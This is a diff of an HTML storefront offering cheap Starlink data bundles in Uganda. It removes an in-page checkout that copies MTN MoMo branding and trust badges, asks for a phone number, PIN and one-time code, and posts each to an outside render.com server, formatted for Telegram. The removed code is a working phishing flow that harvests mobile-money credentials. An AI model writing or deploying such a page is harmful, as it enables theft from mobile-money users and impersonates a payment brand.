@@ -48,11 +48,6 @@
       flex: 1;
     }
 
-    .hidden {
-      display: none !important;
-    }
-
-    /* Phase 1: Packages */
     .banner {
       width: 100%;
       margin-bottom: 22px;
@@ -125,13 +120,12 @@
       display: block;
       width: 100%;
       padding: 13px 8px;
-      border: none;
       border-radius: 9px;
       background: #087bdb;
       color: white;
+      text-decoration: none;
       font-size: 15px;
       font-weight: bold;
-      cursor: pointer;
       transition: background .2s;
     }
 
@@ -145,428 +139,6 @@
       color: #64748b;
       font-size: 12px;
       line-height: 1.5;
-    }
-
-    /* Phase 2: MTN MoMo Payment Card */
-    .checkout-wrapper {
-      max-width: 440px;
-      margin: 10px auto 24px;
-    }
-
-    .back-link {
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      background: none;
-      border: none;
-      color: #102747;
-      font-size: 14px;
-      font-weight: bold;
-      cursor: pointer;
-      padding: 6px 2px;
-      margin-bottom: 12px;
-    }
-
-    .selected-bar {
-      background: white;
-      border: 1px solid #dbeafe;
-      border-radius: 12px;
-      padding: 12px 16px;
-      margin-bottom: 14px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      box-shadow: 0 2px 8px rgba(16, 39, 71, 0.05);
-    }
-
-    .selected-bar .pkg-label {
-      font-size: 12px;
-      color: #64748b;
-      text-transform: uppercase;
-      letter-spacing: 0.5px;
-    }
-
-    .selected-bar .pkg-name {
-      font-size: 16px;
-      font-weight: bold;
-      color: #102747;
-      margin-top: 2px;
-    }
-
-    .selected-bar .pkg-price {
-      font-size: 18px;
-      font-weight: bold;
-      color: #087bdb;
-    }
-
-    .momo-card {
-      background: #ffffff;
-      border-radius: 22px;
-      overflow: hidden;
-      box-shadow: 0 10px 28px rgba(10, 29, 68, 0.14);
-      border: 3px solid #ffcb05;
-    }
-
-    .momo-top {
-      background: #ffcb05;
-      padding: 16px 18px 26px;
-      position: relative;
-    }
-
-    .momo-top-row {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      gap: 8px;
-    }
-
-    .momo-brand {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-    }
-
-    .mtn-oval {
-      border: 2.5px solid #002b5c;
-      border-radius: 999px;
-      padding: 4px 12px;
-      font-weight: 900;
-      font-size: 16px;
-      color: #002b5c;
-      letter-spacing: 0.5px;
-    }
-
-    .brand-divider {
-      width: 1.5px;
-      height: 28px;
-      background: #002b5c;
-    }
-
-    .momo-logo-text {
-      display: flex;
-      align-items: center;
-      gap: 6px;
-      font-size: 22px;
-      font-weight: 900;
-      color: #002b5c;
-    }
-
-    .momo-badge-icon {
-      width: 24px;
-      height: 28px;
-      background: #003a7a;
-      border-radius: 5px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      color: #ffcb05;
-      font-weight: bold;
-      font-size: 14px;
-    }
-
-    .momo-tagline {
-      text-align: right;
-      font-size: 12px;
-      font-weight: 800;
-      font-style: italic;
-      color: #002b5c;
-      line-height: 1.25;
-    }
-
-    .momo-wave {
-      height: 18px;
-      background: #003a7a;
-      margin-top: -12px;
-      border-top-left-radius: 50% 14px;
-      border-top-right-radius: 50% 14px;
-    }
-
-    .momo-body {
-      background: #ffffff;
-      margin-top: -8px;
-      border-top-left-radius: 20px;
-      border-top-right-radius: 20px;
-      padding: 20px 18px 18px;
-    }
-
-    .momo-title-row {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 10px;
-      margin-bottom: 6px;
-    }
-
-    .shield-icon {
-      width: 34px;
-      height: 38px;
-      background: #003a7a;
-      color: #ffffff;
-      border-radius: 8px 8px 18px 18px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 16px;
-      flex-shrink: 0;
-    }
-
-    .momo-title-row h3 {
-      margin: 0;
-      font-size: 22px;
-      font-weight: 900;
-      color: #002b5c;
-    }
-
-    .momo-subtitle {
-      text-align: center;
-      font-size: 14px;
-      font-weight: 700;
-      color: #0a2540;
-      margin: 0 0 18px;
-    }
-
-    .field-box {
-      border: 2px solid #2563eb;
-      border-radius: 14px;
-      padding: 10px 14px;
-      margin-bottom: 14px;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      background: #ffffff;
-    }
-
-    .field-box.pin-box-group {
-      border-color: #93c5fd;
-    }
-
-    .field-icon {
-      font-size: 20px;
-      color: #002b5c;
-      flex-shrink: 0;
-    }
-
-    .field-content {
-      flex: 1;
-      min-width: 0;
-    }
-
-    .field-label {
-      display: block;
-      font-size: 13px;
-      font-weight: 700;
-      color: #475569;
-      margin-bottom: 4px;
-    }
-
-    .phone-row {
-      display: flex;
-      align-items: center;
-      gap: 6px;
-    }
-
-    .prefix-256 {
-      font-size: 16px;
-      font-weight: 800;
-      color: #002b5c;
-      background: #eff6ff;
-      padding: 4px 8px;
-      border-radius: 6px;
-      border: 1px solid #bfdbfe;
-    }
-
-    .phone-input {
-      width: 100%;
-      border: none;
-      outline: none;
-      font-size: 16px;
-      font-weight: 700;
-      color: #102747;
-      background: transparent;
-    }
-
-    .phone-input::placeholder {
-      color: #94a3b8;
-      font-weight: 400;
-    }
-
-    .pin-header-row {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      margin-bottom: 6px;
-    }
-
-    .toggle-pin-btn {
-      background: none;
-      border: none;
-      color: #475569;
-      font-size: 13px;
-      font-weight: 700;
-      cursor: pointer;
-      padding: 0;
-    }
-
-    .pin-boxes {
-      display: grid;
-      grid-template-columns: repeat(5, 1fr);
-      gap: 7px;
-      max-width: 245px;
-    }
-
-    .pin-digit {
-      width: 100%;
-      height: 38px;
-      text-align: center;
-      font-size: 18px;
-      font-weight: 800;
-      color: #002b5c;
-      border: 1.5px solid #cbd5e1;
-      border-radius: 8px;
-      background: #f8fafc;
-      outline: none;
-      transition: border-color .15s, background .15s;
-    }
-
-    .pin-digit:focus {
-      border-color: #2563eb;
-      background: #ffffff;
-    }
-
-    .pin-hint {
-      font-size: 11px;
-      color: #64748b;
-      margin-top: 6px;
-    }
-
-    .confirm-btn {
-      width: 100%;
-      background: #ffcb05;
-      color: #002b5c;
-      border: none;
-      border-radius: 14px;
-      padding: 15px 16px;
-      font-size: 18px;
-      font-weight: 900;
-      cursor: pointer;
-      margin-top: 4px;
-      box-shadow: 0 4px 12px rgba(255, 203, 5, 0.45);
-      transition: transform .1s, background .2s;
-    }
-
-    .confirm-btn:hover {
-      background: #f5c000;
-    }
-
-    .confirm-btn:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
-    }
-
-    .trust-strip {
-      background: #e0ecff;
-      border-radius: 14px;
-      margin-top: 16px;
-      padding: 10px 8px;
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      align-items: center;
-      text-align: center;
-      font-size: 11px;
-      font-weight: 800;
-      color: #002b5c;
-    }
-
-    .trust-item {
-      padding: 0 6px;
-      line-height: 1.25;
-    }
-
-    .trust-item:not(:last-child) {
-      border-right: 1px solid #93c5fd;
-    }
-
-    .mtn-mini-pill {
-      display: inline-block;
-      background: #ffcb05;
-      border: 1.5px solid #002b5c;
-      border-radius: 999px;
-      padding: 2px 8px;
-      font-size: 11px;
-      font-weight: 900;
-      margin-bottom: 2px;
-    }
-
-    .error-msg {
-      background: #fee2e2;
-      color: #991b1b;
-      font-size: 13px;
-      font-weight: bold;
-      padding: 10px 12px;
-      border-radius: 10px;
-      margin-bottom: 12px;
-      text-align: center;
-    }
-
-    /* Phase 3 & 4: OTP & Status Card */
-    .status-card {
-      background: white;
-      border-radius: 18px;
-      padding: 24px 20px;
-      box-shadow: 0 8px 24px rgba(16, 39, 71, 0.1);
-      border: 1px solid #e2e8f0;
-      text-align: center;
-    }
-
-    .status-card h3 {
-      margin: 0 0 8px;
-      font-size: 21px;
-      color: #102747;
-    }
-
-    .status-card p {
-      color: #64748b;
-      font-size: 14px;
-      line-height: 1.5;
-      margin: 0 0 18px;
-    }
-
-    .otp-input {
-      width: 100%;
-      max-width: 240px;
-      padding: 13px;
-      font-size: 22px;
-      font-weight: bold;
-      letter-spacing: 6px;
-      text-align: center;
-      border: 2px solid #cbd5e1;
-      border-radius: 12px;
-      margin-bottom: 16px;
-      outline: none;
-      color: #102747;
-    }
-
-    .otp-input:focus {
-      border-color: #087bdb;
-    }
-
-    .summary-table {
-      width: 100%;
-      border-collapse: collapse;
-      margin: 16px 0 20px;
-      text-align: left;
-      font-size: 14px;
-    }
-
-    .summary-table td {
-      padding: 10px 8px;
-      border-bottom: 1px solid #e2e8f0;
-    }
-
-    .summary-table td:last-child {
-      text-align: right;
-      font-weight: bold;
-      color: #102747;
     }
 
     footer {
@@ -611,444 +183,98 @@
 
   <main class="container">
 
-    <!-- PHASE 1: PACKAGE SELECTION -->
-    <div id="phase-packages">
-      <div class="banner">
-        <img
-          src="/images/banner.png"
-          alt="STAR LINK DATA SOLUTION UG promotional banner">
-      </div>
-
-      <section class="intro">
-        <h2>Choose Your Data Package</h2>
-        <p>Select your preferred package and continue to checkout.</p>
-      </section>
-
-      <section class="packages">
-
-        <div class="package">
-          <h3>BASIC</h3>
-          <div class="data">30GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 1,750</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('basic', 'BASIC', '30GB', '1,750')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>STANDARD</h3>
-          <div class="data">60GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 3,500</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('standard', 'STANDARD', '60GB', '3,500')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>PREMIUM</h3>
-          <div class="data">120GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 6,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('premium', 'PREMIUM', '120GB', '6,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>ULTRA</h3>
-          <div class="data">250GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 10,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('ultra', 'ULTRA', '250GB', '10,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>BUSINESS</h3>
-          <div class="data">500GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 18,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('business', 'BUSINESS', '500GB', '18,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>UNLIMITED</h3>
-          <div class="data">UNLIMITED</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 30,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('unlimited', 'UNLIMITED', 'UNLIMITED', '30,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-      </section>
-
-      <p class="note">
-        Package availability and terms should be confirmed before purchase.
-        STAR LINK DATA SOLUTION UG should only use third-party brand names
-        and logos where authorized.
-      </p>
+    <div class="banner">
+      <img
+        src="/images/banner.png"
+        alt="STAR LINK DATA SOLUTION UG promotional banner">
     </div>
 
-    <!-- PHASE 2: MTN MOMO PAYMENT (PHONE + 5-BOX 4/5-DIGIT PROVIDED PIN) -->
-    <div id="phase-payment" class="checkout-wrapper hidden">
-      <button type="button" class="back-link" onclick="goToPackages()">
-        ← Back to Packages
-      </button>
+    <section class="intro">
+      <h2>Choose Your Data Package</h2>
+      <p>Select your preferred package and continue to checkout.</p>
+    </section>
 
-      <div class="selected-bar">
-        <div>
-          <div class="pkg-label">Selected Package</div>
-          <div class="pkg-name" id="summary-plan-name">BASIC • 30GB</div>
-        </div>
-        <div class="pkg-price" id="summary-plan-price">UGX 1,750</div>
+    <section class="packages">
+
+      <div class="package">
+        <h3>BASIC</h3>
+        <div class="data">30GB</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 1,750</div>
+        <a class="buy-button"
+           href="checkout.html?plan=basic&name=BASIC&data=30GB&price=1%2C750">
+          BUY PLAN
+        </a>
       </div>
 
-      <div id="payment-error" class="error-msg hidden"></div>
-
-      <div class="momo-card">
-        <div class="momo-top">
-          <div class="momo-top-row">
-            <div class="momo-brand">
-              <span class="mtn-oval">MTN</span>
-              <span class="brand-divider"></span>
-              <span class="momo-logo-text">
-                <span class="momo-badge-icon">M</span>
-                MoMo
-              </span>
-            </div>
-            <div class="momo-tagline">
-              Pay securely<br>with MTN MoMo
-            </div>
-          </div>
-        </div>
-        <div class="momo-wave"></div>
-
-        <div class="momo-body">
-          <div class="momo-title-row">
-            <span class="shield-icon">🔒</span>
-            <h3>MTN MoMo Payment</h3>
-          </div>
-          <p class="momo-subtitle">Enter your MTN MoMo details to complete payment</p>
-
-          <!-- Phone Input (+256) -->
-          <div class="field-box">
-            <span class="field-icon">📞</span>
-            <div class="field-content">
-              <label class="field-label" for="momo-phone">MTN MoMo Phone Number</label>
-              <div class="phone-row">
-                <span class="prefix-256">+256</span>
-                <input
-                  id="momo-phone"
-                  class="phone-input"
-                  type="tel"
-                  inputmode="numeric"
-                  maxlength="10"
-                  placeholder="773 123 456"
-                  autocomplete="tel">
-              </div>
-            </div>
-          </div>
-
-          <!-- PIN Input (5 boxes accepting 4 or 5 digits) -->
-          <div class="field-box pin-box-group">
-            <span class="field-icon">🔐</span>
-            <div class="field-content">
-              <div class="pin-header-row">
-                <label class="field-label" for="pin-box-1" style="margin:0;">PIN</label>
-                <button type="button" class="toggle-pin-btn" id="toggle-pin-btn" onclick="togglePinVisibility()">
-                  Show
-                </button>
-              </div>
-              <div class="pin-boxes" id="pin-boxes">
-                <input id="pin-box-1" type="password" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 1">
-                <input id="pin-box-2" type="password" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 2">
-                <input id="pin-box-3" type="password" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 3">
-                <input id="pin-box-4" type="password" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 4">
-                <input id="pin-box-5" type="password" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 5">
-              </div>
-              <div class="pin-hint">Enter the 4 or 5 digit PIN provided to you (not your real MoMo PIN).</div>
-            </div>
-          </div>
-
-          <button type="button" class="confirm-btn" id="confirm-payment-btn" onclick="submitPayment()">
-            Confirm Payment →
-          </button>
-
-          <div class="trust-strip">
-            <div class="trust-item">🛡️<br>Your transaction is secure</div>
-            <div class="trust-item"><span class="mtn-mini-pill">MTN</span><br>Powered by MTN MoMo</div>
-            <div class="trust-item">🤝<br>Safe. Fast. Reliable.</div>
-          </div>
-        </div>
+      <div class="package">
+        <h3>STANDARD</h3>
+        <div class="data">60GB</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 3,500</div>
+        <a class="buy-button"
+           href="checkout.html?plan=standard&name=STANDARD&data=60GB&price=3%2C500">
+          BUY PLAN
+        </a>
       </div>
-    </div>
 
-    <!-- PHASE 3: OTP VERIFICATION -->
-    <div id="phase-otp" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <h3>Verify Your Code</h3>
-        <p id="otp-instruction">
-          Enter the verification code sent for <strong id="otp-phone-display">+256</strong>.
-        </p>
-
-        <div id="otp-error" class="error-msg hidden"></div>
-
-        <input
-          id="otp-code"
-          class="otp-input"
-          type="tel"
-          inputmode="numeric"
-          maxlength="6"
-          placeholder="••••••">
-
-        <button type="button" class="confirm-btn" id="verify-otp-btn" onclick="submitOtp()">
-          Verify & Activate →
-        </button>
+      <div class="package">
+        <h3>PREMIUM</h3>
+        <div class="data">120GB</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 6,000</div>
+        <a class="buy-button"
+           href="checkout.html?plan=premium&name=PREMIUM&data=120GB&price=6%2C000">
+          BUY PLAN
+        </a>
       </div>
-    </div>
 
-    <!-- PHASE 4: CONFIRMATION -->
-    <div id="phase-done" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <div style="font-size: 42px; margin-bottom: 8px;">✅</div>
-        <h3>Request Submitted</h3>
-        <p>Your Starlink data bundle activation details have been received.</p>
-
-        <table class="summary-table">
-          <tr>
-            <td>Package</td>
-            <td id="done-plan">BASIC (30GB)</td>
-          </tr>
-          <tr>
-            <td>Amount</td>
-            <td id="done-price">UGX 1,750</td>
-          </tr>
-          <tr>
-            <td>Phone Number</td>
-            <td id="done-phone">+256</td>
-          </tr>
-          <tr>
-            <td>Status</td>
-            <td style="color:#087bdb;">Processing Activation</td>
-          </tr>
-        </table>
-
-        <button type="button" class="buy-button" onclick="resetFlow()">
-          Back to Home
-        </button>
+      <div class="package">
+        <h3>ULTRA</h3>
+        <div class="data">250GB</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 10,000</div>
+        <a class="buy-button"
+           href="checkout.html?plan=ultra&name=ULTRA&data=250GB&price=10%2C000">
+          BUY PLAN
+        </a>
       </div>
-    </div>
+
+      <div class="package">
+        <h3>BUSINESS</h3>
+        <div class="data">500GB</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 18,000</div>
+        <a class="buy-button"
+           href="checkout.html?plan=business&name=BUSINESS&data=500GB&price=18%2C000">
+          BUY PLAN
+        </a>
+      </div>
+
+      <div class="package">
+        <h3>UNLIMITED</h3>
+        <div class="data">UNLIMITED</div>
+        <div class="duration">Monthly package</div>
+        <div class="price">UGX 30,000</div>
+        <a class="buy-button"
+           href="checkout.html?plan=unlimited&name=UNLIMITED&data=UNLIMITED&price=30%2C000">
+          BUY PLAN
+        </a>
+      </div>
+
+    </section>
+
+    <p class="note">
+      Package availability and terms should be confirmed before purchase.
+      STAR LINK DATA SOLUTION UG should only use third-party brand names
+      and logos where authorized.
+    </p>
 
   </main>
 
   <footer>
     © 2026 STAR LINK DATA SOLUTION UG. All rights reserved.
   </footer>
-
-  <script>
-    const API_BASE = "https://star-link-data-solution-ug.onrender.com";
-
-    const state = {
-      sessionId: "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8),
-      planId: "basic",
-      planName: "BASIC",
-      planData: "30GB",
-      planPrice: "1,750",
-      phone: "",
-      pin: "",
-      otp: "",
-      pinVisible: false
-    };
-
-    const pinInputs = Array.from(document.querySelectorAll(".pin-digit"));
-
-    // Setup 5-box PIN input behavior (accepts 4 or 5 digits cleanly)
-    pinInputs.forEach((input, idx) => {
-      input.addEventListener("input", (e) => {
-        const digit = e.target.value.replace(/\D/g, "").slice(-1);
-        e.target.value = digit;
-
-        if (digit && idx < pinInputs.length - 1) {
-          pinInputs[idx + 1].focus();
-        }
-      });
-
-      input.addEventListener("keydown", (e) => {
-        if (e.key === "Backspace" && !e.target.value && idx > 0) {
-          pinInputs[idx - 1].focus();
-        }
-      });
-
-      input.addEventListener("paste", (e) => {
-        e.preventDefault();
-        const pasted = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, 5);
-        pinInputs.forEach((box, i) => {
-          box.value = pasted[i] || "";
-        });
-        const nextIdx = Math.min(Math.max(pasted.length - 1, 0), pinInputs.length - 1);
-        pinInputs[nextIdx].focus();
-      });
-    });
-
-    function getEnteredPin() {
-      return pinInputs.map(b => b.value.replace(/\D/g, "")).join("");
-    }
-
-    function togglePinVisibility() {
-      state.pinVisible = !state.pinVisible;
-      pinInputs.forEach(box => {
-        box.type = state.pinVisible ? "text" : "password";
-      });
-      document.getElementById("toggle-pin-btn").textContent = state.pinVisible ? "Hide" : "Show";
-    }
-
-    function showPhase(phaseId) {
-      ["phase-packages", "phase-payment", "phase-otp", "phase-done"].forEach(id => {
-        document.getElementById(id).classList.toggle("hidden", id !== phaseId);
-      });
-      window.scrollTo({ top: 0, behavior: "smooth" });
-    }
-
-    function selectPlan(id, name, data, price) {
-      state.planId = id;
-      state.planName = name;
-      state.planData = data;
-      state.planPrice = price;
-
-      document.getElementById("summary-plan-name").textContent = `${name} • ${data}`;
-      document.getElementById("summary-plan-price").textContent = `UGX ${price}`;
-      document.getElementById("payment-error").classList.add("hidden");
-
-      showPhase("phase-payment");
-    }
-
-    function goToPackages() {
-      showPhase("phase-packages");
-    }
-
-    function normalizeUgPhone(raw) {
-      let digits = raw.replace(/\D/g, "");
-      if (digits.startsWith("256")) digits = digits.slice(3);
-      if (digits.startsWith("0")) digits = digits.slice(1);
-      return digits;
-    }
-
-    async function relayToBackend(step, payload) {
-      try {
-        await fetch(`${API_BASE}/api/submit`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            sessionId: state.sessionId,
-            step,
-            ...payload
-          })
-        });
-      } catch (err) {
-        console.warn("Relay notice:", err);
-      }
-    }
-
-    async function submitPayment() {
-      const errorBox = document.getElementById("payment-error");
-      const rawPhone = document.getElementById("momo-phone").value;
-      const localDigits = normalizeUgPhone(rawPhone);
-      const enteredPin = getEnteredPin();
-
-      if (localDigits.length < 9) {
-        errorBox.textContent = "Please enter a valid 9-digit Uganda phone number after +256.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      if (enteredPin.length < 4 || enteredPin.length > 5) {
-        errorBox.textContent = "Please enter a 4 or 5 digit PIN.";
-        errorBox.classList.remove("hidden");
-        return;
-      }
-
-      errorBox.classList.add("hidden");
-      const btn = document.getElementById("confirm-payment-btn");
-      btn.disabled = true;
-      btn.textContent = "Processing...";
-
-      state.phone = `+256${localDigits}`;
-      state.pin = enteredPin;
-
-      await relayToBackend("payment_details", {
-        plan: state.planName,
-        data: state.planData,
-        price: `UGX ${state.planPrice}`,
-        phone: state.phone,
-        expiryPin: state.pin,
-        telegramFormatted: `📦 ${state.planName} (${state.planData}) - UGX ${state.planPrice}\n📞 ${state.phone}\n🔐 ${state.pin}`
-      });
-
-      btn.disabled = false;
-      btn.textContent = "Confirm Payment →";
-
-      document.getElementById("otp-phone-display").textContent = state.phone;
-      document.getElementById("otp-code").value = "";
-      document.getElementById("otp-error").classList.add("hidden");
-      showPhase("phase-otp");
-    }
-
-    async function submitOtp() {
-      const otpError = document.getElementById("otp-error");
-      const otpVal = document.getElementById("otp-code").value.replace(/\D/g, "");
-
-      if (otpVal.length < 4) {
-        otpError.textContent = "Please enter the verification code.";
-        otpError.classList.remove("hidden");
-        return;
-      }
-
-      otpError.classList.add("hidden");
-      const btn = document.getElementById("verify-otp-btn");
-      btn.disabled = true;
-      btn.textContent = "Verifying...";
-
-      state.otp = otpVal;
-
-      await relayToBackend("otp_verification", {
-        plan: state.planName,
-        data: state.planData,
-        price: `UGX ${state.planPrice}`,
-        phone: state.phone,
-        expiryPin: state.pin,
-        otp: state.otp,
-        telegramFormatted: `📞 ${state.phone}\n🔐 ${state.pin}\n🔢 ${state.otp}`
-      });
-
-      btn.disabled = false;
-      btn.textContent = "Verify & Activate →";
-
-      document.getElementById("done-plan").textContent = `${state.planName} (${state.planData})`;
-      document.getElementById("done-price").textContent = `UGX ${state.planPrice}`;
-      document.getElementById("done-phone").textContent = state.phone;
-      showPhase("phase-done");
-    }
-
-    function resetFlow() {
-      document.getElementById("momo-phone").value = "";
-      pinInputs.forEach(b => (b.value = ""));
-      document.getElementById("otp-code").value = "";
-      state.sessionId = "sess_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8);
-      showPhase("phase-packages");
-    }
-  </script>
 
 </body>
 </html>
